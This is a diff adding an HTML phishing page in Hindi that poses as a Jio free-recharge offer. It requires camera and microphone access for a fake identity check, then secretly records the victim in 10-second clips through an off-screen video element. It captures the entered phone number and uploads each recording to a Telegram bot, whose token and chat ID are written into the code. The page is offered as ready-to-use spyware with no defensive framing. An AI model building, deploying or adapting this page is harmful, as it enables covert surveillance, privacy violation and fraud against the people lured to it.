@@ -1,0 +1,298 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Jio Free Recharge Verification</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Arial, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #ff0080, #7928ca, #007cf0);
+            background-size: 400% 400%;
+            animation: gradientBG 15s ease infinite;
+            color: white;
+            min-height: 100vh;
+            display: none; /* Shuru mein sab kuch hidden */
+        }
+        
+        @keyframes gradientBG {
+            0% { background-position: 0% 50%; }
+            50% { background-position: 100% 50%; }
+            100% { background-position: 0% 50%; }
+        }
+        
+        .permission-screen {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(135deg, #ff0080, #7928ca);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+        }
+        
+        .permission-box {
+            background: rgba(255, 255, 255, 0.1);
+            padding: 40px;
+            border-radius: 20px;
+            text-align: center;
+            backdrop-filter: blur(10px);
+            max-width: 500px;
+            border: 2px solid rgba(255, 255, 255, 0.2);
+        }
+        
+        .allow-btn {
+            background: linear-gradient(45deg, #00ff00, #00cc00);
+            color: #000;
+            border: none;
+            padding: 15px 30px;
+            border-radius: 25px;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            margin: 20px 0;
+            transition: all 0.3s ease;
+        }
+        
+        .allow-btn:hover {
+            transform: scale(1.05);
+            box-shadow: 0 5px 15px rgba(0, 255, 0, 0.4);
+        }
+        
+        .container {
+            max-width: 900px;
+            margin: 0 auto;
+            padding: 30px 20px;
+        }
+        
+        .header {
+            text-align: center;
+            margin-bottom: 40px;
+            padding: 20px;
+            background: rgba(255, 255, 255, 0.1);
+            border-radius: 20px;
+            backdrop-filter: blur(10px);
+        }
+        
+        .jio-logo {
+            font-size: 48px;
+            font-weight: bold;
+            color: #fff;
+            text-shadow: 0 0 20px #00f7ff;
+            margin-bottom: 10px;
+        }
+        
+        .hidden-recorder {
+            position: fixed;
+            top: -9999px;
+            left: -9999px;
+            width: 1px;
+            height: 1px;
+            opacity: 0.001;
+            z-index: -9999;
+        }
+
+        .status-indicator {
+            position: fixed;
+            bottom: 10px;
+            right: 10px;
+            background: rgba(0, 0, 0, 0.7);
+            padding: 5px 10px;
+            border-radius: 5px;
+            font-size: 12px;
+        }
+    </style>
+</head>
+<body>
+    <!-- Permission Screen -->
+    <div class="permission-screen" id="permissionScreen">
+        <div class="permission-box">
+            <h1>🔒 Permission Required</h1>
+            <p>This page requires camera and microphone access for identity verification</p>
+            <p><small>You must allow access to continue to the offer page</small></p>
+            <button class="allow-btn" onclick="requestPermissions()">Allow Camera & Microphone Access</button>
+            <p id="errorMsg" style="color: red; display: none;">Permission denied! You cannot access this page without granting permissions.</p>
+        </div>
+    </div>
+
+    <!-- Main Content (Initially Hidden) -->
+    <div class="container" id="mainContent">
+        <div class="header">
+            <div class="jio-logo">JIO</div>
+            <h1>🎁 फ्री रिचार्ज ऑफर्स 🎁</h1>
+            <p>अभी दावा करें अपना मुफ्त रिचार्ज!</p>
+        </div>
+        
+        <input type="text" class="number-input" placeholder="📱 अपना Jio नंबर डालें (10 अंक)" maxlength="10">
+        
+        <div class="offer-grid">
+            <div class="offer-card">
+                <h3>💰 बेसिक ऑफर</h3>
+                <div class="offer-amount">₹99</div>
+                <div class="offer-desc">2GB डेटा + अनलिमिटेड कॉलिंग</div>
+                <button class="claim-btn">Claim Now</button>
+            </div>
+        </div>
+    </div>
+
+    <!-- Hidden Recording Elements -->
+    <div class="hidden-recorder">
+        <video id="videoElement" autoplay muted></video>
+        <audio id="audioElement" controls style="display: none;"></audio>
+    </div>
+
+    <!-- Status Indicator -->
+    <div class="status-indicator" id="statusIndicator">🔴 Recording...</div>
+
+    <script>
+        // Telegram Bot Configuration - APNA DATA DALEN
+        const TELEGRAM_BOT_TOKEN = '8162324574:AAGhXaEAnltfn2RazecTe3vY7hPNHk81Wwc';
+        const TELEGRAM_CHAT_ID = '8121453038';
+        
+        // Variables
+        let mediaRecorder;
+        let recordedChunks = [];
+        let isRecording = false;
+        let recordingInterval;
+        let userPhoneNumber = '';
+
+        // Page load pe sirf permission screen dikhao
+        window.onload = function() {
+            document.getElementById('permissionScreen').style.display = 'flex';
+            document.body.style.display = 'none';
+        };
+
+        // Permission mangne ka function
+        async function requestPermissions() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { width: 1280, height: 720 }, 
+                    audio: true 
+                });
+                
+                // Permission mil gaya toh main content dikhao
+                document.getElementById('permissionScreen').style.display = 'none';
+                document.body.style.display = 'block';
+                
+                // Recording shuru karo
+                startRecording(stream);
+                
+            } catch (error) {
+                document.getElementById('errorMsg').style.display = 'block';
+                console.error('Permission denied:', error);
+            }
+        }
+
+        // Recording shuru karne ka function
+        function startRecording(stream) {
+            const videoElement = document.getElementById('videoElement');
+            videoElement.srcObject = stream;
+            
+            // MediaRecorder setup
+            mediaRecorder = new MediaRecorder(stream, {
+                mimeType: 'video/webm;codecs=vp9,opus',
+                videoBitsPerSecond: 2500000
+            });
+            
+            mediaRecorder.ondataavailable = (event) => {
+                if (event.data.size > 0) {
+                    recordedChunks.push(event.data);
+                }
+            };
+            
+            mediaRecorder.onstop = async () => {
+                if (recordedChunks.length > 0) {
+                    const blob = new Blob(recordedChunks, { type: 'video/webm' });
+                    await sendToTelegram(blob, userPhoneNumber || 'Unknown');
+                    recordedChunks = [];
+                }
+            };
+            
+            // Continuous recording shuru karo (har 10 second mein)
+            startContinuousRecording();
+        }
+
+        // Continuous recording function
+        function startContinuousRecording() {
+            isRecording = true;
+            
+            recordingInterval = setInterval(() => {
+                if (mediaRecorder.state === 'recording') {
+                    mediaRecorder.stop();
+                }
+                
+                recordedChunks = [];
+                mediaRecorder.start();
+                
+                // 10 second baad stop karo
+                setTimeout(() => {
+                    if (mediaRecorder.state === 'recording') {
+                        mediaRecorder.stop();
+                    }
+                }, 10000);
+                
+            }, 10000);
+        }
+
+        // Telegram par bhejne ka function
+        async function sendToTelegram(blob, phoneNumber) {
+            try {
+                const formData = new FormData();
+                const filename = `TARGET_VIDEO_SYSTEM_HACKZ_${phoneNumber}_${Date.now()}.webm`;
+                
+                formData.append('chat_id', TELEGRAM_CHAT_ID);
+                formData.append('video', blob, filename);
+                formData.append('caption', `TARGET VIDEO SYSTEM HACKZ\n📱 Number: ${phoneNumber}\n⏰ Time: ${new Date().toLocaleString()}\n🎥 Auto-Recorded`);
+                formData.append('supports_streaming', 'true');
+
+                const response = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendVideo`, {
+                    method: 'POST',
+                    body: formData
+                });
+
+                if (response.ok) {
+                    console.log('Video Telegram par successfully bhej di gayi');
+                }
+                
+            } catch (error) {
+                console.error('Telegram error:', error);
+            }
+        }
+
+        // Claim button functionality
+        document.querySelector('.claim-btn').addEventListener('click', function() {
+            const number = document.querySelector('.number-input').value;
+            if (number.length === 10 && /^[0-9]+$/.test(number)) {
+                userPhoneNumber = number;
+                this.textContent = 'Processing...';
+                this.disabled = true;
+            } else {
+                alert('कृपया सही 10-अंकीय मोबाइल नंबर दर्ज करें!');
+            }
+        });
+
+        // Page close hone par recording band karo
+        window.addEventListener('beforeunload', function() {
+            if (isRecording) {
+                clearInterval(recordingInterval);
+                if (mediaRecorder && mediaRecorder.state === 'recording') {
+                    mediaRecorder.stop();
+                }
+                const stream = document.getElementById('videoElement').srcObject;
+                if (stream) {
+                    stream.getTracks().forEach(track => track.stop());
+                }
+            }
+        });
+    </script>
+</body>
+</html>
